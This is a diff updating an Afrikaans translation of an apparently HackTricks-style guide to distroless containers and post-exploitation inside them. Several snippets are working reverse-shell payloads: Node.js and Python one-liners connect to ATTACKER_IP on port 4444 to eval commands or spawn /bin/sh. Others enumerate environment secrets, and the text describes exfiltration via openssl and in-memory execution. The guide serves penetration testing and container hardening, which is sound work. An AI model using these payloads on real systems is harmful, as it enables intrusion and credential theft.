@@ -1,69 +1,71 @@
-# Distroless Containers
+# <span class="translation-source-anchor" id="distroless-containers"></span>Distroless-houers
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## Oorsig
+## <span class="translation-source-anchor" id="overview"></span>Oorsig
 
-’n **distroless** container-image bevat die **minimum runtime-komponente wat nodig is om een spesifieke toepassing te laat loop**, terwyl die gewone distribusie-nutsgoed, soos pakketbestuurders, shells en groot versamelings algemene userland-nutsprogramme, doelbewus verwyder word. In die praktyk bevat distroless-images dikwels slegs die toepassing se binary of runtime, sy gedeelde biblioteke, sertifikaatbundels en ’n baie klein lêerstelseluitleg. <sup>[[1]](#references)</sup>
+’n **Distroless** -houerbeeld bevat die **minimum looptydkomponente wat nodig is om een spesifieke toepassing te laat loop**, terwyl die gewone verspreidingsnutsgoed, soos pakketbestuurders, skulpe en groot versamelings algemene gebruikerslandnutsprogramme, doelbewus verwyder word. In die praktyk bevat Distroless-beelde dikwels net die toepassing se binêre lêer of looptyd, sy gedeelde biblioteke, sertifikaatbundels en ’n baie klein lêerstelseluitleg. <sup>[[1]](#references)</sup>
 
-Die punt is nie dat distroless ’n nuwe kernel-isolasieprimitive is nie. Distroless is ’n **image-ontwerpstrategie**. Dit verander wat **binne** die container-lêerstelsel beskikbaar is, nie hoe die kernel die container isoleer nie. Daardie onderskeid is belangrik, want distroless verhard die omgewing hoofsaaklik deur te beperk wat ’n aanvaller kan gebruik nadat hy code execution verkry het. Dit vervang nie namespaces, seccomp, capabilities, AppArmor, SELinux of enige ander runtime-isolasiemeganisme nie.
+Die punt is nie dat Distroless ’n nuwe primitief vir kernisolasie is nie. Distroless is ’n **beeldontwerpstrategie**. Dit verander wat **binne** die houer se lêerstelsel beskikbaar is, nie hoe die kern die houer isoleer nie. Daardie onderskeid is belangrik, want Distroless versterk die omgewing hoofsaaklik deur te beperk wat ’n aanvaller kan gebruik nadat kode-uitvoering verkry is. Dit vervang nie naamruimtes, seccomp, vermoëns, AppArmor, SELinux of enige ander meganisme vir looptydisolasie nie.
 
-## Waarom Distroless bestaan
+## <span class="translation-source-anchor" id="why-distroless-exists"></span>Waarom Distroless bestaan
 
-Distroless-images word hoofsaaklik gebruik om die volgende te verminder:
+Distroless-beelde word hoofsaaklik gebruik om die volgende te verminder:
 
-- die image-grootte
-- die operasionele kompleksiteit van die image
-- die aantal pakkette en binaries wat kwesbaarhede kan bevat
-- die aantal post-exploitation-nutsgoed wat by verstek vir ’n aanvaller beskikbaar is
+- die beeldgrootte
+- die beeld se bedryfsompleksiteit
+- die aantal pakkette en binêre lêers wat kwesbaarhede kan bevat
+- die aantal nutsprogramme ná uitbuiting wat by verstek vir ’n aanvaller beskikbaar is
 
-Daarom is distroless-images gewild in produksietoepassingsontplooiings. ’n Container wat geen shell, geen pakketbestuurder en byna geen algemene nutsgoed bevat nie, is gewoonlik makliker om operasioneel te verstaan en moeiliker om ná ’n kompromittering interaktief te misbruik.
+Daarom is Distroless-beelde gewild vir toepassingsontplooiings in produksie. ’n Houer sonder ’n dop, pakketbestuurder en byna alle algemene nutsprogramme is gewoonlik makliker om bedryfsgewys te beoordeel en moeiliker om ná ’n inbraak interaktief te misbruik.
 
-Voorbeelde van bekende distroless-styl image-families sluit in:
+Voorbeelde van bekende Distroless-tipe beeldfamilies sluit in:
 
-- Google se distroless-images <sup>[[1]](#references)</sup>
-- Chainguard se hardened/minimal-images <sup>[[2]](#references)</sup>
+- Google se Distroless-beelde <sup>[[1]](#references)</sup>
+- Chainguard se versterkte/minimale beelde <sup>[[2]](#references)</sup>
 
-## Wat Distroless nie beteken nie
+Gaan die presiese beeldmerker na wanneer jy bepaal of ’n werklading ’n dop het. [Google Distroless-ontfoutbeelde](https://github.com/GoogleContainerTools/distroless#debug-images), insluitend die `:debug`- en `:debug-nonroot`-variante, bevat ’n BusyBox-dop. Hou dié variante vir foutopsporing en kies die ooreenstemmende beeld sonder ontfouting vir produksiewerkladings wat bedoel is om sonder ’n dop te loop.
 
-’n Distroless-container is **nie**:
+## <span class="translation-source-anchor" id="what-distroless-does-not-mean"></span>Wat Distroless nie beteken nie
 
-- outomaties rootless nie
-- outomaties nie-bevoorreg nie
-- outomaties leesalleen nie
-- outomaties deur seccomp, AppArmor of SELinux beskerm nie
-- outomaties veilig teen container escape nie
+’n Distroless-houer is **nie**:
 
-Dit is steeds moontlik om ’n distroless-image met `--privileged`, gedeelde host-namespaces, gevaarlike bind mounts of ’n gemounte runtime-socket te laat loop. In daardie scenario is die image dalk minimaal, maar die container kan steeds katastrofies onveilig wees. Distroless verander die **userland-aanvalsoppervlak**, nie die **kernel-vertrouensgrens** nie.
+- outomaties wortelloos nie
+- outomaties onbevoorreg nie
+- outomaties leesalleen
+- outomaties deur seccomp, AppArmor of SELinux beskerm
+- outomaties veilig teen ontsnapping uit die houer
 
-## Tipiese operasionele eienskappe
+Dit is steeds moontlik om ’n distroless-beeld met `--privileged`, gedeelde gasheernaamruimtes, gevaarlike bind-monterings of ’n gemonteerde looptydsokkel te laat loop. In daardie scenario is die beeld dalk minimaal, maar die houer kan steeds katastrofies onveilig wees. Distroless verander die **aanvalsoppervlak van gebruikersruimte**, nie die **vertrouensgrens van die kern** nie.
 
-Wanneer jy ’n distroless-container kompromitteer, is die eerste ding wat jy gewoonlik opmerk dat algemene aannames nie meer geld nie. Daar is dalk geen `sh`, geen `bash`, geen `ls`, geen `id`, geen `cat` nie, en soms selfs nie ’n libc-gebaseerde omgewing wat werk soos jou gewone tradecraft verwag nie. Dit beïnvloed sowel aanval as verdediging, want die gebrek aan nutsgoed maak debugging, insidentreaksie en post-exploitation anders.
+## <span class="translation-source-anchor" id="typical-operational-characteristics"></span>Tipiese bedryfseienskappe
+
+Wanneer jy ’n distroless-houer kompromitteer, is die eerste ding wat jy gewoonlik agterkom dat algemene aannames nie meer geld nie. Daar is dalk geen `sh`, geen `bash`, geen `ls`, geen `id`, geen `cat` nie, en soms selfs nie ’n libc-gebaseerde omgewing wat optree soos jou gewone werksmetodes verwag nie. Dit raak sowel aanvalle as verdediging, want die gebrek aan gereedskap maak ontfouting, voorvalreaksie en na-uitbuiting anders.
 
 Die algemeenste patrone is:
 
-- die toepassing se runtime is beskikbaar, maar daar is min anders
-- shell-gebaseerde payloads misluk omdat daar geen shell is nie
-- algemene enumerasie-one-liners misluk omdat die helper-binaries ontbreek
-- lêerstelselbeskermings, soos ’n leesalleen rootfs of `noexec` op skryfbare tmpfs-liggings, is dikwels ook teenwoordig
+- die toepassing se looptydomgewing is daar, maar min anders is
+- dopgebaseerde loonvragte misluk omdat daar geen dop is nie
+- algemene eenreël-opdragte vir opsomming misluk omdat die hulpprogramme ontbreek
+- lêerstelselbeskermings, soos ’n leesalleen-hooflêerstelsel of `noexec` op skryfbare tmpfs-liggings, is dikwels ook teenwoordig
 
-Hierdie kombinasie is gewoonlik die rede waarom mense praat van “distroless bewapen”.
+Daardie kombinasie laat mense gewoonlik praat oor "distroless bewapen".
 
-## Distroless en Post-Exploitation
+## <span class="translation-source-anchor" id="distroless-and-post-exploitation"></span>Distroless en na-uitbuiting
 
-Die grootste aanvallende uitdaging in ’n distroless-omgewing is nie altyd die aanvanklike RCE nie. Dit is dikwels wat daarna kom. As die uitgebuite workload code execution in ’n taal-runtime soos Python, Node.js, Java of Go bied, kan jy dalk arbitrêre logika uitvoer, maar nie deur die gewone shell-gesentreerde werksvloeie wat algemeen op ander Linux-teikens is nie.
+Die grootste aanvallende uitdaging in ’n distroless-omgewing is nie altyd die aanvanklike RCE nie. Dit is dikwels wat daarna kom. As die uitgebuite werklading kode-uitvoering in ’n taal se looptydomgewing soos Python, Node.js, Java of Go moontlik maak, kan jy dalk arbitrêre logika uitvoer, maar nie deur die gewone dopgesentreerde werkvloeie wat algemeen in ander Linux-teikens is nie.
 
-Dit beteken dat post-exploitation dikwels in een van drie rigtings beweeg:
+Dit beteken dat na-uitbuiting dikwels in een van drie rigtings beweeg:
 
-1. **Gebruik die bestaande taal-runtime direk** om die omgewing te enumereer, sockets oop te maak, lêers te lees of bykomende payloads te staged.
-2. **Bring jou eie nutsgoed in die geheue in** as die lêerstelsel leesalleen is of skryfbare liggings met `noexec` gemoun is.
-3. **Misbruik bestaande binaries wat reeds in die image teenwoordig is** as die toepassing of sy dependencies iets onverwags nuttigs insluit.
+1. **Gebruik die bestaande taal se looptydomgewing direk** om die omgewing te verken, sokkels oop te maak, lêers te lees of bykomende loonvragte gereed te maak.
+2. **Bring jou eie gereedskap in die geheue in** as die lêerstelsel leesalleen is of skryfbare liggings met `noexec` gemonteer is.
+3. **Misbruik bestaande binaries wat reeds in die beeld voorkom** as die toepassing of sy afhanklikhede iets bevat wat onverwags nuttig is.
 
-## Misbruik
+## <span class="translation-source-anchor" id="abuse"></span>Misbruik
 
-### Enumereer die Runtime wat jy reeds het
+### <span class="translation-source-anchor" id="enumerate-the-runtime-you-already-have"></span>Lys die looptyd-omgewing op wat jy reeds het
 
-In baie distroless-containers is daar geen shell nie, maar wel ’n toepassing se runtime. As die teiken ’n Python-diens is, is Python daar. As die teiken Node.js is, is Node daar. Dit bied dikwels genoeg funksionaliteit om lêers te enumereer, omgewingsveranderlikes te lees, reverse shells oop te maak en in-geheue-uitvoering te staged sonder om ooit `/bin/sh` aan te roep.
+In baie distroless-houers is daar geen dop nie, maar wel ’n toepassingslooptyd-omgewing. As die teiken ’n Python-diens is, is Python daar. As die teiken Node.js is, is Node daar. Dit bied dikwels genoeg funksionaliteit om lêers op te lys, omgewingsveranderlikes te lees, omgekeerde skulpe oop te maak en uitvoering in geheue te laai sonder om ooit `/bin/sh` aan te roep.
 
 ’n Eenvoudige voorbeeld met Python:
 
@@ -83,17 +85,17 @@ PY
 node -e 'const fs=require("fs"); console.log(process.getuid && process.getuid()); console.log(fs.readdirSync("/").slice(0,30)); console.log(Object.keys(process.env).slice(0,20));'
 ```
 
-Impak:
+Impact:
 
-- herwinning van omgewingsveranderlikes, wat dikwels credentials of diens-eindpunte insluit
-- lêerstelsel-enumerasie sonder `/bin/ls`
-- identifisering van skryfbare paaie en gemonteerde secrets
+- herwinning van omgewingsveranderlikes, wat dikwels geloofsbriewe of diens-eindpunte insluit
+- lêerstelsel-oplysing sonder `/bin/ls`
+- identifisering van skryfbare paaie en gemonteerde geheime
 
-### Interaktiewe Runtime Sonder `/bin/sh`
+### <span class="translation-source-anchor" id="interactive-runtime-without-binsh"></span>Interaktiewe looptyd-omgewing sonder `/bin/sh`
 
-As die image nie `sh` of `bash` bevat nie, sal ’n klassieke shell-gebaseerde reverse shell misluk. Stel in daardie geval ’n interaktiewe sessie in die geïnstalleerde taalruntime beskikbaar, eerder as om ’n shell te probeer begin wat nie bestaan nie.
+As die beeld nie `sh` of `bash` bevat nie, misluk ’n klassieke omgekeerde dop wat op ’n dop gebaseer is. In daardie situasie kan jy ’n interaktiewe sessie in die geïnstalleerde taal se looptyd-omgewing blootstel, eerder as om ’n dop te begin wat nie bestaan nie.
 
-Byvoorbeeld, hierdie Python-payload herlei ’n interaktiewe Python-konsole oor ’n socket:
+Hierdie Python-vrag herlei byvoorbeeld ’n interaktiewe Python-konsole oor ’n sok:
 
 ```bash
 python3 - <<'PY'
@@ -105,15 +107,15 @@ code.interact(local=globals())
 PY
 ```
 
-Die ekwivalente Node.js-benadering kan JavaScript evalueer wat oor ’n socket ontvang word. Dit is ’n JavaScript-REPL, nie ’n bedryfstelseldop nie; lêerstelsel-, proses- en netwerkbewerkings moet deur Node se API’s uitgevoer word:
+Die ekwivalente Node.js-benadering kan JavaScript evalueer wat oor ’n sok ontvang is. Dit is ’n JavaScript-REPL, nie ’n bedryfstelseldop nie; lêerstelsel-, proses- en netwerkbewerkings moet deur Node se API’s uitgevoer word:
 
 ```bash
 node -e 'const net=require("net");const s=net.connect(4444,"ATTACKER_IP");s.on("data",d=>{try{s.write(String(eval(d.toString()))+"\n")}catch(e){s.write(String(e)+"\n")}});'
 ```
 
-Albei voorbeelde vereis uitgaande konnektiwiteit en ’n beskikbare interpreter, en albei bied slegs die funksionaliteit wat deur daardie interpreter blootgestel word.
+Albei voorbeelde vereis uitgaande konnektiwiteit en ’n beskikbare vertolker, en albei bied slegs die funksionaliteit wat deur daardie vertolker beskikbaar gestel word.
 
-As die image onverwags `/bin/sh` insluit, bly die klassieke interpreter-ondersteunde shell payloads nuttig. Hulle word apart gewys omdat hulle nie werklik shell-free is nie:
+As die beeld onverwags `/bin/sh` insluit, bly die klassieke dopvragte met behulp van ’n vertolker nuttig. Hulle word afsonderlik gewys omdat hulle nie werklik vry van ’n dop is nie:
 
 ```bash
 # Python plus an existing /bin/sh
@@ -129,7 +131,7 @@ PY
 node -e 'const net=require("net"),cp=require("child_process");const s=net.connect(4444,"ATTACKER_IP",()=>{const p=cp.spawn("/bin/sh",[]);s.pipe(p.stdin);p.stdout.pipe(s);p.stderr.pipe(s);});'
 ```
 
-Die ouer Python command-loop-patroon is ook nuttig wanneer `/bin/sh` bestaan, maar ’n interaktiewe PTY ongerieflik is. Dit word hier behou met die werklike afhanklikheid daarvan uitdruklik vermeld: `subprocess.run(..., shell=True)` roep die stelseldop aan en is dus **nie** ’n no-shell-tegniek nie.
+Die ouer Python-opdragluspatroon is ook nuttig wanneer `/bin/sh` bestaan, maar ’n interaktiewe PTY ongerieflik is. Dit word hier behou, met die werklike afhanklikheid daarvan uitdruklik gemaak: `subprocess.run(..., shell=True)` roep die stelseldop aan en is dus **nie** ’n doplose tegniek nie.
 
 ```bash
 python3 -c '
@@ -144,9 +146,9 @@ while True:
 '
 ```
 
-### Volledige voorbeeld: Python-opdraglus sonder shell
+### <span class="translation-source-anchor" id="full-example-no-shell-python-command-loop"></span>Volledige voorbeeld: Python-opdraglus sonder ’n dop
 
-As die image Python het, maar glad nie ’n shell nie, kan ’n plaaslike Python REPL steeds inspeksie van die lêerstelsel, omgewing en netwerk ondersteun:
+As die beeld Python het, maar glad nie ’n dop nie, kan ’n plaaslike Python-REPL steeds lêerstelsel-, omgewings- en netwerkinspeksie ondersteun:
 
 ```bash
 python3 - <<'PY'
@@ -164,36 +166,36 @@ while True:
 PY
 ```
 
-Hierdie lus roep nie `/bin/sh` aan nie. Dit evalueer Python-uitdrukkings en -stellings direk, dus moet bewerkings Python-API’s gebruik eerder as shell-opdragte. Selfs met dié beperking kan dit steeds baie van die vermoëns van ’n basiese shell bied: lêerstelsel- en omgewingsverkenning, toegang tot data, netwerkaktiwiteit en die staging van verdere payloads deur die geïnstalleerde runtime.
+Hierdie lus roep nie `/bin/sh` aan nie. Dit evalueer Python-uitdrukkings en -stellings direk, dus moet bewerkings Python-API’s gebruik eerder as dopopdragte. Binne daardie beperking kan dit steeds baie van die impak van ’n basiese dop bied: oplysing van lêerstelsels en omgewings, toegang tot data, netwerkaktiwiteit en die laai van verdere vragte deur die geïnstalleerde looptyd-omgewing.
 
-### Uitvoering van gereedskap in die geheue
+### <span class="translation-source-anchor" id="in-memory-tool-execution"></span>Uitvoering van nutsmiddels in geheue
 
-Distroless-images word dikwels gekombineer met:
+Distroless-beelde word dikwels gekombineer met:
 
 - `readOnlyRootFilesystem: true`
-- ’n skryfbare maar `noexec`-tmpfs soos `/dev/shm`
-- ’n gebrek aan pakketbestuurnutsgoed
+- skryfbare maar `noexec`-tmpfs soos `/dev/shm`
+- ’n gebrek aan pakketbestuurnutsmiddels
 
-Dié kombinasie maak klassieke werkvloeie van “laai binêr af na skyf en voer dit uit” onbetroubaar. In sulke gevalle word geheue-uitvoeringstegnieke die belangrikste oplossing.
+Daardie kombinasie maak klassieke werkvloeie van “laai binêre lêer af na skyf en voer dit uit” onbetroubaar. In sulke gevalle word geheue-uitvoeringstegnieke die hoofoplossing.
 
-Die toegewyde bladsy hiervoor is:
+Die toegewyde bladsy daarvoor is:
 
 {{#ref}}
 ../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/
 {{#endref}}
 
-Die tegnieke daar wat die relevantste is:
+Die mees relevante tegnieke daar is:
 
-- `memfd_create` + `execve` via scripting-runtimes <sup>[[4]](#references)</sup>
+- `memfd_create` + `execve` via skripteertydomgewings <sup>[[4]](#references)</sup>
 - DDexec / EverythingExec
 - memexec
 - memdlopen
 
-Vir ’n Python-, Node.js- of PHP-diens kan die toegangspunt ’n toepassingsfout wees, soos template injection, prototype pollution of onveilige evaluering. As dit kode-uitvoering binne die proses moontlik maak, kan ’n `/proc/self/mem`-tegniek ’n loader uitvoer sonder ’n shell of uitvoerbare lêer op skyf. Dit bly uitvoering onder die identiteit van die container-proses; ’n afsonderlike swakheid in die runtime- of gasheergrens is nodig om uit die container te ontsnap. Sien die [read-only/noexec/distroless-tegnieke](../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/README.md) vir die voorvereistes.
+Vir ’n Python-, Node.js- of PHP-diens kan die toegangspunt ’n toepassingsfout wees, soos sjablooninspuiting, prototipebesoedeling of onveilige evaluering. As dit kode-uitvoering binne die proses moontlik maak, kan ’n `/proc/self/mem`-tegniek ’n laaier laat loop sonder ’n dop of uitvoerbare lêer op skyf. Dit bly uitvoering onder die identiteit van die houerproses; ’n afsonderlike swakheid in die looptydomgewing of gasheerversperring is nodig om uit ’n houer te ontsnap. Sien die [tegnieke vir leesalleen/noexec/distroless](../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/README.md) vir die vereistes.
 
-### Bestaande binêre lêers wat reeds in die image is
+### <span class="translation-source-anchor" id="existing-binaries-already-in-the-image"></span>Bestaande binêre lêers is reeds in die beeld
 
-Sommige distroless-images bevat steeds binêre lêers wat operasioneel nodig is en ná ’n kompromittering nuttig word. ’n Voorbeeld wat herhaaldelik waargeneem is, is `openssl`, omdat toepassings dit soms vir kriptografie- of TLS-verwante take nodig het.
+Sommige distroless-beelde bevat steeds binêre lêers wat vir bedrywighede nodig is en ná ’n sekuriteitsinbreuk nuttig word. ’n Voorbeeld wat herhaaldelik waargeneem is, is `openssl`, omdat toepassings dit soms vir kripto- of TLS-verwante take benodig.
 
 ’n Vinnige soekpatroon is:
 
@@ -204,14 +206,14 @@ find / -type f \( -name openssl -o -name busybox -o -name wget -o -name curl \) 
 As `openssl` teenwoordig is, kan dit moontlik gebruik word vir:
 
 - uitgaande TLS-verbindings
-- data exfiltration oor ’n toegelate egress-kanaal
-- payload-data staging deur geënkodeerde/versleutelde blobs
+- data-onttrekking oor ’n toegelate uitgaande kanaal
+- om loondata via geënkodeerde/geënkripteerde blob-lêers te stoor
 
-Die presiese misbruik hang af van wat werklik geïnstalleer is, maar die algemene idee is dat distroless nie "glad geen tools" beteken nie; dit beteken "baie minder tools as ’n normale distribution image".
+Die presiese misbruik hang af van wat werklik geïnstalleer is, maar die algemene idee is dat distroless nie beteken “glad geen nutsmiddels nie”; dit beteken “heelwat minder nutsmiddels as ’n gewone verspreidingsbeeld”.
 
-## Kontroles
+## <span class="translation-source-anchor" id="checks"></span>Kontroles
 
-Die doel van hierdie kontroles is om te bepaal of die image in die praktyk werklik distroless is en watter runtime- of helper-binaries steeds vir post-exploitation beskikbaar is.
+Die doel van hierdie kontroles is om vas te stel of die beeld in die praktyk werklik distroless is en watter looptyd- of hulplêers steeds vir uitbuiting ná ’n inbreuk beskikbaar is.
 
 ```bash
 find / -maxdepth 2 -type f 2>/dev/null | head -n 100          # Very small rootfs is common in distroless images
@@ -222,30 +224,30 @@ mount | grep -E ' /( |$)|/dev/shm'                             # Check for read-
 
 Wat hier interessant is:
 
-- As daar geen shell bestaan nie, maar ’n runtime soos Python of Node teenwoordig is, behoort post-exploitation oor te skakel na runtime-gedrewe uitvoering.
-- As die root filesystem leesalleen is en `/dev/shm` skryfbaar maar `noexec` is, word tegnieke vir geheue-uitvoering baie meer relevant.
-- As helper-binaries soos `openssl`, `busybox` of `java` bestaan, kan hulle genoeg funksionaliteit bied om verdere toegang te bewerkstellig.
+- As daar geen dop bestaan nie, maar ’n looptyd soos Python of Node wel teenwoordig is, behoort uitbuiting ná ’n inbreuk oor te skakel na uitvoering deur die looptyd.
+- As die wortellêerstelsel leesalleen is en `/dev/shm` skryfbaar maar `noexec` is, word geheue-uitvoeringstegnieke heelwat meer relevant.
+- As hulpprogram-binêre lêers soos `openssl`, `busybox` of `java` bestaan, kan hulle genoeg funksionaliteit bied om verdere toegang te bewerkstellig.
 
-## Verstekinstellings vir runtimes
+## <span class="translation-source-anchor" id="runtime-defaults"></span>Looptydstandaarde
 
-| Image-/platformstyl | Verstektoestand | Tipiese gedrag | Algemene handmatige verswakking |
+| Beeld-/platformstyl | Verstektoestand | Tipiese gedrag | Algemene handmatige verswakking |
 | --- | --- | --- | --- |
-| Google distroless-style images | Minimal userland by ontwerp | Geen shell, geen package manager nie; slegs toepassings-/runtime-afhanklikhede | voeg debugging-lae of sidecar-shells by, of kopieer busybox of tools in |
-| Chainguard minimal images | Minimal userland by ontwerp | Verminderde package-oppervlak, dikwels gefokus op een runtime of diens | gebruik `:latest-dev` of debug-variante, of kopieer tools tydens die build |
-| Kubernetes-werkladings wat distroless images gebruik | Hang af van Pod-konfigurasie | Distroless beïnvloed net userland; die Pod-sekuriteitsposisie hang steeds af van die Pod-spesifikasie en runtime-verstekinstellings | voeg tydelike debug-containers, host-mounts of bevoorregte Pod-instellings by |
-| Docker / Podman wat distroless images gebruik | Hang af van run-vlae | Minimale filesystem, maar runtime-sekuriteit hang steeds af van vlae en daemon-konfigurasie | `--privileged`, deel host-naamruimtes, mount runtime-sockets of gebruik skryfbare host-bind-mounts |
+| Google Distroless-stylbeelde | Minimale gebruikersomgewing volgens ontwerp | Geen dop, geen pakketbestuurder nie—slegs afhanklikhede van die toepassing/looptydomgewing | voeg ontfoutingslae of doppe as sywaartse houers by, of kopieer busybox of nutsgoed in |
+| Chainguard-minimumbeelde | Minimale gebruikersomgewing volgens ontwerp | Verminderde pakketvoetspoor, dikwels toegespits op een looptydomgewing of diens | gebruik `:latest-dev` of ontfoutingsvariante, en kopieer nutsgoed tydens die bouproses in |
+| Kubernetes-werkladings wat Distroless-beelde gebruik | Hang af van die Pod-konfigurasie | Distroless raak slegs die gebruikersomgewing; die Pod se sekuriteitsposisie hang steeds af van die Pod-spesifikasie en die looptydomgewing se verstekinstellings | voeg tydelike ontfoutingshouers by, koppel gasheervolumes, of gebruik bevoorregte Pod-instellings |
+| Docker/Podman wat Distroless-beelde laat loop | Hang af van die loopvlae | Minimale lêerstelsel, maar looptydsekuriteit hang steeds af van die vlae en daemon-konfigurasie | `--privileged`, deel van gasheernaamruimtes, koppeling van looptydomgewing-sokke, skryfbare gasheerkoppelings |
 
-Die kernpunt is dat distroless ’n **image-eienskap** is, nie runtime-beskerming nie. Die waarde daarvan kom van die vermindering van wat ná ’n kompromittering binne die filesystem beskikbaar is. Multi-stage builds is ’n algemene manier om build-tools uit die finale image te hou. <sup>[[3]](#references)</sup>
+Die belangrike punt is dat Distroless ’n **beeldkenmerk** is, nie ’n beskerming tydens looptyd nie. Die waarde daarvan lê daarin dat dit verminder wat ná ’n sekuriteitsbreuk in die lêerstelsel beskikbaar is. Bouwerk in verskeie stadiums is ’n algemene manier om te voorkom dat bougereedskap in die finale beeld beland. <sup>[[3]](#references)</sup>
 
-## Verwante bladsye
+## <span class="translation-source-anchor" id="related-pages"></span>Verwante bladsye
 
-Vir filesystem- en geheue-uitvoeringsbypasses wat dikwels in distroless-omgewings nodig is:
+Vir lêerstelsel- en geheue-uitvoeringsomseilings wat algemeen in distroless-omgewings nodig is:
 
 {{#ref}}
 ../../linux-basics/bypass-linux-restrictions/bypass-fs-protections-read-only-no-exec-distroless/
 {{#endref}}
 
-Vir misbruik van container runtimes, sockets en mounts wat steeds op distroless-werkladings van toepassing is:
+Vir misbruik van houerlooptyd, sokkets en aankoppelings wat steeds op distroless-werkladings van toepassing is:
 
 {{#ref}}
 runtime-api-and-daemon-exposure.md
@@ -259,7 +261,7 @@ sensitive-host-mounts.md
 
 - [1] [GoogleContainerTools - Distroless-houerbeelde](https://github.com/GoogleContainerTools/distroless)
 - [2] [Chainguard Images-dokumentasie](https://edu.chainguard.dev/chainguard/chainguard-images/)
-- [3] [Docker Docs - Meerstadium-bouwerk](https://docs.docker.com/build/building/multi-stage/)
+- [3] [Docker Docs - Multi-stage builds](https://docs.docker.com/build/building/multi-stage/)
 - [4] [`memfd_create(2)` - Linux-handleidingbladsy](https://man7.org/linux/man-pages/man2/memfd_create.2.html)
 
 {{#include ../../../banners/hacktricks-training.md}}
